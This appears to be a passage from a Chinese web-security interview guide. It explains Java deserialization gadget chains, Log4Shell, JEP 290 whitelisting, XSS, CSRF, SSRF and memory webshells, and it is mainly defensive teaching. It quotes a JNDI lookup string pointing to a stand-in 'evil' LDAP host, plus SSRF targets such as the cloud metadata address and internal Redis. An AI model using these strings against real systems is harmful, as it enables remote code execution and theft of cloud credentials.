+  <rect x="560" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="584" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">72</text>
+  <rect x="612" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="636" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">44</text>
+  <rect x="664" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="688" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">65</text>
+  <rect x="716" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="740" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">6d</text>
+  <rect x="768" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="792" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">6f</text>
+  <!-- legend rows -->
+  <rect x="40" y="128" width="16" height="12" fill="#fdeceb" stroke="#c62828" stroke-width="1"/>
+  <text x="62" y="139" font-size="11.5" fill="#3d454e">ac ed = STREAM_MAGIC，Java 序列化流的固定开头</text>
+  <rect x="40" y="156" width="16" height="12" fill="#fdf4e3" stroke="#9a6400" stroke-width="1"/>
+  <text x="62" y="167" font-size="11.5" fill="#3d454e">00 05 = STREAM_VERSION，协议版本号</text>
+  <rect x="40" y="184" width="16" height="12" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1"/>
+  <text x="62" y="195" font-size="11.5" fill="#3d454e">73 = TC_OBJECT：后面跟一个对象；72 = TC_CLASSDESC：类描述符</text>
+  <rect x="40" y="212" width="16" height="12" fill="#f2ecfb" stroke="#6a3fa0" stroke-width="1"/>
+  <text x="62" y="223" font-size="11.5" fill="#3d454e">00 07 = 类名长度 7 字节</text>
+  <rect x="40" y="240" width="16" height="12" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1"/>
+  <text x="62" y="251" font-size="11.5" fill="#3d454e">53 65 72 44 65 6d 6f = ASCII 的 SerDemo（7 字节）</text>
+  <rect x="40" y="272" width="820" height="32" rx="5" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1"/>
+  <text x="450" y="293" text-anchor="middle" font-size="12" fill="#1a1d21" font-weight="700">其后：serialVersionUID = 1 ｜ 标志位 SC_SERIALIZABLE ｜ 字段个数 2 ｜ I 类型字段 value</text>
+</svg>
+<figcaption><b>图 4</b> · 流字节解剖。魔数 <code>ac ed 00 05</code> 是所有 Java 序列化流的固定开头——<b>流量侧凭它就能识别可疑载荷</b>。</figcaption>
+</figure>
+
+<table>
+<thead><tr><th>字节</th><th>含义</th></tr></thead>
+<tbody>
+<tr><td><code>ac ed</code></td><td>STREAM_MAGIC，Java 序列化流的固定开头</td></tr>
+<tr><td><code>00 05</code></td><td>STREAM_VERSION，协议版本</td></tr>
+<tr><td><code>73</code></td><td>TC_OBJECT 标记：后面跟一个对象</td></tr>
+<tr><td><code>72</code></td><td>TC_CLASSDESC 标记：后面跟类描述符</td></tr>
+<tr><td><code>00 07</code></td><td>类名长度 7</td></tr>
+<tr><td><code>53 65 72 44 65 6d 6f</code></td><td>ASCII 的 SerDemo</td></tr>
+<tr><td><code>00...00 01</code></td><td>serialVersionUID = 1</td></tr>
+<tr><td><code>49 00 05 76 61 6c</code></td><td>I（int）字段，名长度 5，value</td></tr>
+</tbody>
+</table>
+
+<p>实测 2：反序列化时 readObject 被自动调用——打印出 <code>[钩子] readObject 被调用! name=demo value=42</code>。攻击者的全部算盘就打在这：<strong>只要你反序列化的类图里有任何一个钩子链能走到危险方法，RCE 就成立</strong>。</p>
+
+<p>实测 3：HashMap.readObject 内部调用 putVal → hash() → key.hashCode()。这意味着反序列化一个 HashMap 就会<strong>调任意 key 对象的 hashCode/equals</strong>——这就是"链式调用"的起点。</p>
+
+<p>- <strong>四类钩子入口</strong>：面试高频，如下。</p>
+
+<ul>
+  <li><code>readObject</code> / <code>readResolve</code>：自定义类的还原回调。</li>
+  <li><code>hashCode</code> / <code>equals</code> / <code>compareTo</code>：HashMap、TreeMap、PriorityQueue 还原时被调用。</li>
+  <li><code>toString</code> / <code>finalize</code>：日志、GC 时机触发。</li>
+  <li><code>Proxy.invoke</code>：动态代理还原时进入 InvocationHandler。</li>
+</ul>
+<h2><span class="n">L5</span>gadget chain：为什么"还原对象"能执行代码</h2>
+
+<p>利用链 = <strong>入口钩子 + 传递链 + 危险汇聚点</strong>，全部由 classpath 里现成的类拼成：</p>
+
+<ul>
+  <li><strong>入口</strong>：<code>ObjectInputStream.readObject</code>（或 fastjson 的 <code>JSON.parseObject</code> 带 autoType、log4j2 的 lookup）。</li>
+  <li><strong>传递链</strong>：Collections/BeanUtils/TemplateImpl 等库里的合法方法互相调用（典型如 CommonsCollections 的 Transformer 数组链、<code>TemplatesImpl.getOutputProperties</code> 进字节码加载）。</li>
+  <li><strong>汇聚点</strong>：<code>Runtime.exec</code> / <code>ProcessBuilder.start</code> / JNDI 远程类加载 / 字节码 defineClass。</li>
+</ul>
+
+<figure>
+<svg viewBox="0 0 900 330" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">gadget chain：入口钩子 → 传递链 → 危险汇聚点（每一环都是合法方法）</text>
+  <!-- entry chips -->
+  <rect x="55" y="52" width="240" height="32" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="175" y="73" text-anchor="middle" font-size="11.5" fill="#1a5fb4">原生 readObject 消费不可信流</text>
+  <rect x="330" y="52" width="240" height="32" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="450" y="73" text-anchor="middle" font-size="11.5" fill="#1a5fb4">fastjson @type + autoType</text>
+  <rect x="605" y="52" width="240" height="32" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="725" y="73" text-anchor="middle" font-size="11.5" fill="#1a5fb4">log4j2 ${jndi:...} lookup</text>
+  <!-- collector -->
+  <line x1="175" y1="84" x2="175" y2="104" stroke="#6b7683" stroke-width="1.5"/>
+  <line x1="450" y1="84" x2="450" y2="104" stroke="#6b7683" stroke-width="1.5"/>
+  <line x1="725" y1="84" x2="725" y2="104" stroke="#6b7683" stroke-width="1.5"/>
+  <line x1="175" y1="104" x2="725" y2="104" stroke="#6b7683" stroke-width="1.5"/>
+  <line x1="450" y1="104" x2="450" y2="112" stroke="#6b7683" stroke-width="1.5"/>
+  <polygon points="442,112 458,112 450,128" fill="#6b7683"/>
+  <!-- chain row -->
+  <rect x="48" y="128" width="120" height="48" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="108" y="150" text-anchor="middle" font-size="10" fill="#1a1d21">readObject</text>
+  <text x="108" y="166" text-anchor="middle" font-size="9.5" fill="#6b7683">还原入口</text>
+  <polygon points="168,146 168,158 186,152" fill="#6b7683"/>
+  <rect x="186" y="128" width="120" height="48" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="246" y="150" text-anchor="middle" font-size="10" fill="#1a1d21">hashCode()</text>
+  <text x="246" y="166" text-anchor="middle" font-size="9.5" fill="#6b7683">HashMap 回调</text>
+  <polygon points="306,146 306,158 324,152" fill="#6b7683"/>
+  <rect x="324" y="128" width="120" height="48" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="384" y="150" text-anchor="middle" font-size="10" fill="#1a1d21">compare()</text>
+  <text x="384" y="166" text-anchor="middle" font-size="9.5" fill="#6b7683">TreeMap 回调</text>
+  <polygon points="444,146 444,158 462,152" fill="#6b7683"/>
+  <rect x="462" y="128" width="120" height="48" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="522" y="150" text-anchor="middle" font-size="10" fill="#1a1d21">transform()</text>
+  <text x="522" y="166" text-anchor="middle" font-size="9.5" fill="#6b7683">Transformer 链</text>
+  <polygon points="582,146 582,158 600,152" fill="#6b7683"/>
+  <rect x="600" y="128" width="120" height="48" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="660" y="150" text-anchor="middle" font-size="10" fill="#1a1d21">newTransformer</text>
+  <text x="660" y="166" text-anchor="middle" font-size="9.5" fill="#6b7683">TemplatesImpl</text>
+  <polygon points="720,146 720,158 738,152" fill="#6b7683"/>
+  <rect x="738" y="128" width="120" height="48" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="798" y="150" text-anchor="middle" font-size="10" fill="#c62828">getOutputProps</text>
+  <text x="798" y="166" text-anchor="middle" font-size="9.5" fill="#6b7683">进字节码加载</text>
+  <!-- down arrow -->
+  <line x1="798" y1="176" x2="798" y2="216" stroke="#c62828" stroke-width="1.5"/>
+  <polygon points="790,216 806,216 798,232" fill="#c62828"/>
+  <!-- sink -->
+  <rect x="648" y="232" width="210" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="2"/>
+  <text x="753" y="254" text-anchor="middle" font-size="11.5" font-weight="700" fill="#c62828">Runtime.exec()</text>
+  <text x="753" y="272" text-anchor="middle" font-size="10.5" fill="#3d454e">ProcessBuilder.start / defineClass</text>
+  <!-- left note -->
+  <text x="60" y="252" font-size="12" fill="#1a1d21" font-weight="700">每一环都是受害者 classpath 里的合法方法</text>
+  <text x="60" y="272" font-size="11.5" fill="#3d454e">没有一行是攻击者"注入"的代码——这就是链式调用的可怕之处</text>
+</svg>
+<figcaption><b>图 5</b> · 利用链三层结构。入口三选一，传递链是现成类的互相调用，汇聚点是系统调用——<b>防御必须断在最左边（白名单拒类），断在中间任何一环都会被换链绕过</b>。</figcaption>
+</figure>
+
+<p>- <strong>三类入口的差别</strong>：面试区分度所在，如下表。</p>
+
+<table>
+<thead><tr><th>入口</th><th>触发条件</th><th>历史事故</th></tr></thead>
+<tbody>
+<tr><td>原生反序列化</td><td>任意 <code>readObject</code> 消费不可信流</td><td>大量中间件 CVE</td></tr>
+<tr><td>fastjson autoType</td><td><code>@type</code> 指定任意类 + autoType 开启</td><td>1.2.x 系列反复绕过</td></tr>
+<tr><td>log4j2 JNDI lookup</td><td>日志内容含 <code>${jndi:ldap://...}</code></td><td>Log4Shell（CVE-2021-44228）</td></tr>
+</tbody>
+</table>
+
+<p><strong>log4j2 的链路值得单独画出来</strong>：日志框架为了支持 <code>${ctx:xxx}</code> 这种查找语法，把"日志内容"交给 lookup 解析器——数据又进了语法层（本期第 4 次撞见同一个模型）。<code>${jndi:ldap://evil/Exp}</code> 让它去 LDAP 拿一个 Reference，再按 Reference 指示加载远程类。</p>
+
+<figure>
+<svg viewBox="0 0 900 300" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">Log4Shell 链路：日志内容 → lookup 解析器 → 远程类加载（修复史即防御层次）</text>
+  <!-- chain 5 boxes -->
+  <rect x="40" y="64" width="150" height="46" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="115" y="84" text-anchor="middle" font-size="11" fill="#1a1d21">日志内容</text>
+  <text x="115" y="100" text-anchor="middle" font-size="9.5" fill="#6b7683">${jndi:ldap://evil}</text>
+  <polygon points="190,82 190,94 208,88" fill="#6b7683"/>
+  <rect x="208" y="64" width="150" height="46" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="283" y="84" text-anchor="middle" font-size="11" fill="#1a1d21">lookup 解析器</text>
+  <text x="283" y="100" text-anchor="middle" font-size="9.5" fill="#c62828">数据进语法层</text>
+  <polygon points="358,82 358,94 376,88" fill="#6b7683"/>
+  <rect x="376" y="64" width="150" height="46" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="451" y="84" text-anchor="middle" font-size="11" fill="#1a1d21">JNDI → LDAP</text>
+  <text x="451" y="100" text-anchor="middle" font-size="9.5" fill="#6b7683">查攻击者服务器</text>
+  <polygon points="526,82 526,94 544,88" fill="#6b7683"/>
+  <rect x="544" y="64" width="150" height="46" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="619" y="84" text-anchor="middle" font-size="11" fill="#1a1d21">Reference</text>
+  <text x="619" y="100" text-anchor="middle" font-size="9.5" fill="#6b7683">指定 factory 类</text>
+  <polygon points="694,82 694,94 712,88" fill="#6b7683"/>
+  <rect x="712" y="64" width="150" height="46" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="787" y="84" text-anchor="middle" font-size="11" font-weight="700" fill="#c62828">远程类加载</text>
+  <text x="787" y="100" text-anchor="middle" font-size="9.5" fill="#6b7683">static 块 → RCE</text>
+  <!-- note -->
+  <rect x="40" y="132" width="820" height="30" rx="5" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1"/>
+  <text x="450" y="152" text-anchor="middle" font-size="11.5" fill="#1a1d21">根因与 SQL 注入同构：日志"数据"被交给"语法解析器"——让数据永远不进语法层，第 4 次</text>
+  <!-- fix timeline -->
+  <text x="450" y="192" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">修复史即防御层次（两头都堵）</text>
+  <line x1="120" y1="232" x2="800" y2="232" stroke="#d4dae1" stroke-width="2"/>
+  <polygon points="800,226 800,238 816,232" fill="#d4dae1"/>
+  <rect x="176" y="226" width="12" height="12" rx="2" fill="#1a5fb4"/>
+  <text x="182" y="218" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1a5fb4">2.15.0</text>
+  <text x="182" y="256" text-anchor="middle" font-size="10" fill="#3d454e">禁 lookup</text>
+  <rect x="366" y="226" width="12" height="12" rx="2" fill="#1a5fb4"/>
+  <text x="372" y="218" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1a5fb4">2.16.0</text>
+  <text x="372" y="256" text-anchor="middle" font-size="10" fill="#3d454e">移除 lookup</text>
+  <rect x="556" y="226" width="12" height="12" rx="2" fill="#1e7d3c"/>
+  <text x="562" y="218" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1e7d3c">2.17.0</text>
+  <text x="562" y="256" text-anchor="middle" font-size="10" fill="#3d454e">默认关闭</text>
+  <rect x="700" y="226" width="12" height="12" rx="2" fill="#1e7d3c"/>
+  <text x="706" y="218" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1e7d3c">JDK 8u191</text>
+  <text x="706" y="256" text-anchor="middle" font-size="10" fill="#3d454e">关远程 codebase</text>
+</svg>
+<figcaption><b>图 6</b> · Log4Shell 链路与修复史。2.15 禁 lookup → 2.16 移除 → 2.17 默认关 message lookup，JDK 8u191 起 <code>trustURLCodebase</code> 默认关闭——<b>框架侧层层剥离能力 + JDK 侧限制远程加载，两头都堵才是完整防御</b>。</figcaption>
+</figure>
+
+<div class="box red">
+  <div class="h">红线提示</div>
+  <p>本文不给任何可用载荷。面试讲清"链式调用的起点是 hashCode/equals、终点是 exec、中间全是合法方法"即达到优秀档；主动写利用链反而暴露风险意识不足。</p>
+</div>
+
+<h2><span class="n">L6</span>反序列化防御：白名单是唯一解（实测）</h2>
+
+<p><strong>实测 4：JEP 290 的 <code>ObjectInputFilter</code></strong>（JDK 9+，JDK 17 起配合 JEP 415 上下文过滤器）：</p>
+
+<pre data-lang="Java"><code>ois.setObjectInputFilter(info -&gt; {
+    <span class="k">if</span> (info.serialClass() != <span class="k">null</span>
+            &amp;&amp; !info.serialClass().getName().equals(<span class="s">"SerDemo"</span>)
+            &amp;&amp; !info.serialClass().getName().startsWith(<span class="s">"java."</span>)) {
+        <span class="k">return</span> ObjectInputFilter.Status.REJECTED;   <span class="c">// 非白名单直接拒</span>
+    }
+    <span class="k">return</span> ObjectInputFilter.Status.ALLOWED;
+});</code></pre>
+
+<p>实测输出：<code>SerDemo</code> 放行、<code>java.util.Date</code> 被拒——<code>filter status: REJECTED</code>。<strong>过滤发生在类加载之前</strong>，链子第一环都挂不上，后面自然无从谈起。</p>
+
+<figure>
+<svg viewBox="0 0 900 340" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">防御四层（越往下越可靠）与 JEP 290 过滤时机：拦在类加载之前</text>
+  <!-- left: 4 layers -->
+  <text x="230" y="62" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">防御四层</text>
+  <rect x="60" y="80" width="340" height="46" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="230" y="100" text-anchor="middle" font-size="11.5" font-weight="700" fill="#9a6400">4 · 隔离</text>
+  <text x="230" y="117" text-anchor="middle" font-size="10.5" fill="#3d454e">无外网、低权限进程，RCE 也炸不出去</text>
+  <rect x="60" y="138" width="340" height="46" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="230" y="158" text-anchor="middle" font-size="11.5" font-weight="700" fill="#9a6400">3 · 签名 / 加密流</text>
+  <text x="230" y="175" text-anchor="middle" font-size="10.5" fill="#3d454e">只有持密钥方能构造合法流，防篡改</text>
+  <rect x="60" y="196" width="340" height="46" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="230" y="216" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1a5fb4">2 · 白名单 ObjectInputFilter / JEP 290</text>
+  <text x="230" y="233" text-anchor="middle" font-size="10.5" fill="#3d454e">只放行业务必需类；黑名单必死（gadget 可换）</text>
+  <rect x="60" y="254" width="340" height="46" rx="6" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="2"/>
+  <text x="230" y="274" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1e7d3c">1 · 根本不反序列化</text>
+  <text x="230" y="291" text-anchor="middle" font-size="10.5" fill="#3d454e">换 JSON / Protobuf——无钩子机制，唯一根治</text>
+  <!-- reliability arrow -->
+  <line x1="36" y1="80" x2="36" y2="300" stroke="#6b7683" stroke-width="1.5"/>
+  <polygon points="30,300 42,300 36,314" fill="#6b7683"/>
+  <text x="40" y="330" font-size="10" fill="#6b7683">↓ 可靠性递增</text>
+  <!-- right: filter timing -->
+  <text x="670" y="62" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">JEP 290 过滤时机</text>
+  <rect x="520" y="80" width="300" height="38" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1.5"/>
+  <text x="670" y="104" text-anchor="middle" font-size="11" fill="#1a1d21">字节流进入 ObjectInputStream</text>
+  <polygon points="662,118 678,118 670,132" fill="#6b7683"/>
+  <rect x="520" y="132" width="300" height="38" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="2"/>
+  <text x="670" y="156" text-anchor="middle" font-size="11" font-weight="700" fill="#1a5fb4">ObjectInputFilter 检查（类加载之前）</text>
+  <text x="836" y="156" font-size="10" fill="#c62828">→ REJECTED</text>
+  <polygon points="662,170 678,170 670,184" fill="#6b7683"/>
+  <rect x="520" y="184" width="300" height="38" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1.5"/>
+  <text x="670" y="208" text-anchor="middle" font-size="11" fill="#1a1d21">类加载 + readObject 钩子回调</text>
+  <polygon points="662,222 678,222 670,236" fill="#6b7683"/>
+  <rect x="520" y="236" width="300" height="38" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="670" y="260" text-anchor="middle" font-size="11" fill="#c62828">链式调用 → Runtime.exec</text>
+  <text x="670" y="296" text-anchor="middle" font-size="10.5" fill="#3d454e">过滤在类加载之前——链子第一环都挂不上</text>
+</svg>
+<figcaption><b>图 7</b> · 防御四层与过滤时机。白名单（第 2 层）是现实中的主力，但根治只有第 1 层：<b>能换 JSON/Protobuf 就换</b>。右侧时间线说明为什么白名单有效——它拦在类加载之前，而不是拦在 readObject 里。</figcaption>
+</figure>
+
+<p>- <strong>防御四层</strong>：按可靠性排序如下。</p>
+
+<ol>
+  <li><strong>根本不反序列化</strong>：换 JSON/Protobuf（无钩子机制）。能换就换，这是唯一的根治。</li>
+  <li><strong>白名单过滤</strong>：<code>ObjectInputFilter</code> / JEP 290，只允许业务需要的类。注意黑名单必死——历史上的 <code>--add-opens</code>、<code>resolveClass</code> 黑名单被绕过无数次，因为 gadget 可以换（新库、新类、新链）。</li>
+  <li><strong>签名 / 加密流</strong>：只有持有密钥方能构造合法流，防篡改。</li>
+  <li><strong>隔离</strong>：反序列化放在无外网、低权限的进程里，即使 RCE 也炸不出去。</li>
+</ol>
+
+<p><strong>fastjson / Jackson 同理</strong>：fastjson 的 safeMode（1.2.68+）直接关掉 autoType；Jackson 的 <code>defaultTyping</code> 默认关闭，开它等于把 <code>@type</code> 递给攻击者。<strong>多态反序列化开关（@type / defaultTyping / autoType）是审查代码时的必查项</strong>。</p>
+<h2><span class="n">L7</span>XSS：输出编码是唯一解</h2>
+
+<p>XSS 的本质是数据进了浏览器的语法层——HTML 解析、JS 解析或 URL 解析都算。三类：</p>
+
+<ul>
+  <li><strong>反射型</strong>：恶意内容在 URL 参数里，随响应回显，一次性。</li>
+  <li><strong>存储型</strong>：恶意内容入库，每个访问者都中招——危害最大的一类。</li>
+  <li><strong>DOM 型</strong>：后端根本没参与，前端 JS 用 <code>innerHTML</code> / <code>eval</code> 把脏数据当代码跑。</li>
+</ul>
+
+<figure>
+<svg viewBox="0 0 900 300" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">XSS 三类与防御：数据进浏览器语法层，编码让数据永远不成语法</text>
+  <!-- 3 cards -->
+  <rect x="40" y="56" width="260" height="88" rx="8" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="170" y="82" text-anchor="middle" font-size="12" font-weight="700" fill="#1a5fb4">反射型</text>
+  <text x="170" y="102" text-anchor="middle" font-size="10.5" fill="#3d454e">恶意内容在 URL 参数里</text>
+  <text x="170" y="120" text-anchor="middle" font-size="10.5" fill="#3d454e">随响应回显，一次性</text>
+  <rect x="320" y="56" width="260" height="88" rx="8" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="450" y="82" text-anchor="middle" font-size="12" font-weight="700" fill="#c62828">存储型（危害最大）</text>
+  <text x="450" y="102" text-anchor="middle" font-size="10.5" fill="#3d454e">恶意内容入库</text>
+  <text x="450" y="120" text-anchor="middle" font-size="10.5" fill="#3d454e">每个访问者都中招</text>
+  <rect x="600" y="56" width="260" height="88" rx="8" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="730" y="82" text-anchor="middle" font-size="12" font-weight="700" fill="#9a6400">DOM 型</text>
+  <text x="730" y="102" text-anchor="middle" font-size="10.5" fill="#3d454e">后端不参与</text>
+  <text x="730" y="120" text-anchor="middle" font-size="10.5" fill="#3d454e">innerHTML / eval 当代码跑</text>
+  <!-- defense strip -->
+  <line x1="450" y1="144" x2="450" y2="156" stroke="#6b7683" stroke-width="1.5"/>
+  <polygon points="442,156 458,156 450,172" fill="#6b7683"/>
+  <rect x="40" y="172" width="820" height="44" rx="6" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="450" y="192" text-anchor="middle" font-size="12" font-weight="700" fill="#1e7d3c">防御：按输出位置选编码（HTML 实体 / 属性 / JS / URL / JSON）</text>
+  <text x="450" y="209" text-anchor="middle" font-size="10.5" fill="#3d454e">编码函数必须匹配输出位置——用错位置等于没编码</text>
+  <!-- second line -->
+  <rect x="40" y="232" width="820" height="44" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1.5"/>
+  <text x="450" y="252" text-anchor="middle" font-size="11.5" fill="#1a1d21">CSP 第二道闸：Content-Security-Policy: script-src 'self'</text>
+  <text x="450" y="269" text-anchor="middle" font-size="10.5" fill="#c62828">过滤关键字（script / onerror）是伪防御——大小写、事件属性、伪协议的变体无穷多</text>
+</svg>
+<figcaption><b>图 8</b> · XSS 三类与防御层次。与 SQL 注入同构：编码让数据永远不成语法。<b>黑名单关键字过滤与反序列化黑名单是同一个必死结构</b>。</figcaption>
+</figure>
+
+<p>防御与 SQL 注入同构：<strong>编码让数据永远不成语法</strong>。关键在于编码函数必须匹配输出位置：</p>
+
+<table>
+<thead><tr><th>输出位置</th><th>编码方式</th><th>错误示范</th></tr></thead>
+<tbody>
+<tr><td>HTML 元素之间</td><td>HTML 实体编码（<code>&amp; &lt; &gt; " '</code>）</td><td>只转 <code>&lt;</code> 不转 <code>'</code></td></tr>
+<tr><td>HTML 属性</td><td>属性编码 + 引号包裹</td><td><code>value=${x}</code> 不加引号</td></tr>
+<tr><td>JS 字符串内</td><td>JS 编码（<code>\x</code> / <code>\u</code>）</td><td>用 HTML 编码代替</td></tr>
+<tr><td>URL 参数</td><td>URL 编码</td><td>直接拼 <code>href=${x}</code></td></tr>
+<tr><td>JSON 响应</td><td>JSON 编码（注意 <code>&lt;/script&gt;</code>）</td><td><code>text/html</code> 返回 JSON</td></tr>
+</tbody>
+</table>
+
+<p><strong>CSP 是第二道闸</strong>：<code>Content-Security-Policy: script-src 'self'</code> 让内联脚本与外源脚本失效，即使编码有漏网之鱼也执行不起来。<strong>过滤黑名单关键字（script、onerror）是伪防御</strong>——大小写、事件属性、<code>javascript:</code> 伪协议的变体无穷多，和反序列化黑名单是同一个必死结构。</p>
+
+<h2><span class="n">L8</span>CSRF 与 SSRF：浏览器与服务端各自的"被信任"</h2>
+
+<p><strong>CSRF</strong>：浏览器对同源 Cookie 的"自动携带"是信任来源。攻击者页面诱导你的浏览器向银行发转账请求——浏览器自动带上你的登录态，服务端看到合法 Cookie 就放行。</p>
+
+<figure>
+<svg viewBox="0 0 900 290" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">CSRF 与越权：身份 / 意愿的两种错配，防御完全不同</text>
+  <!-- left panel CSRF -->
+  <rect x="40" y="56" width="400" height="150" rx="8" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="240" y="84" text-anchor="middle" font-size="13" font-weight="700" fill="#9a6400">CSRF：身份是真的，意愿是假的</text>
+  <text x="60" y="112" font-size="11" fill="#3d454e">攻击者页面 → 诱导浏览器发转账请求</text>
+  <text x="60" y="134" font-size="11" fill="#3d454e">浏览器自动带上你的登录 Cookie</text>
+  <text x="60" y="156" font-size="11" fill="#3d454e">服务端看到合法 Cookie 就放行</text>
+  <rect x="60" y="170" width="360" height="24" rx="4" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1"/>
+  <text x="240" y="187" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1e7d3c">防来源：CSRF Token + SameSite + 二次确认</text>
+  <!-- right panel IDOR -->
+  <rect x="460" y="56" width="400" height="150" rx="8" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="660" y="84" text-anchor="middle" font-size="13" font-weight="700" fill="#1a5fb4">越权：意愿是真的，身份不够</text>
+  <text x="480" y="112" font-size="11" fill="#3d454e">用户 A 改个 id 就读/写用户 B 的数据</text>
+  <text x="480" y="134" font-size="11" fill="#3d454e">请求是本人发的（意愿真）</text>
+  <text x="480" y="156" font-size="11" fill="#3d454e">但权限不够（身份不够）</text>
+  <rect x="480" y="170" width="360" height="24" rx="4" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1"/>
+  <text x="660" y="187" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1e7d3c">防权限：资源级鉴权（不是只判"已登录"）</text>
+  <!-- bottom SSRF -->
+  <rect x="40" y="224" width="820" height="46" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1.5"/>
+  <text x="450" y="245" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1a1d21">SSRF：服务端替你发请求——协议与目标双重白名单</text>
+  <text x="450" y="262" text-anchor="middle" font-size="10.5" fill="#3d454e">只允许 http/https + 解析后 IP 网段校验（防 DNS rebinding），云元数据 / 内网硬拦截</text>
+</svg>
+<figcaption><b>图 9</b> · CSRF 与越权是两种不同的错配：前者查<b>来源</b>（Token / SameSite），后者查<b>权限</b>（每个接口对当前主体鉴权）。SSRF 则是服务端"被信任"地替攻击者发请求。</figcaption>
+</figure>
+
+<p>- <strong>三条防线</strong>：</p>
+
+<ol>
+  <li><strong>CSRF Token</strong>：服务端下发随机 token，写操作必须携带——跨站页面拿不到（同源策略保护）。</li>
+  <li><strong>SameSite Cookie</strong>（<code>SameSite=Lax/Strict</code>）：浏览器层面拒绝跨站携带 Cookie，现代浏览器默认 Lax。</li>
+  <li><strong>关键操作二次确认 / 验证码</strong>：兜底。</li>
+</ol>
+
+<p><strong>SSRF</strong>：服务端替你发请求，攻击者把内网地址塞进 URL 参数（<code>?url=http://169.254.169.254/...</code> 云元数据、<code>http://127.0.0.1:6379</code> 内网 Redis）。防御是<strong>协议与目标双重白名单</strong>：只允许 <code>http/https</code>、只允许解析后的 IP 在业务网段内（注意 DNS rebinding——先解析再校验，或者校验时把解析结果钉住）。</p>
+
+<h2><span class="n">L9</span>内存马：无文件的持久化</h2>
+
+<p>一次成功的漏洞利用之后——不管是反序列化还是文件上传——攻击者可以不留任何文件，直接往 Web 容器注册一个 Filter/Servlet/Listener，之后所有请求都过它的手。这类"无文件后门"叫内存马，即内存 Webshell。</p>
+
+<figure>
+<svg viewBox="0 0 900 300" xmlns="http://www.w3.org/2000/svg" role="img">
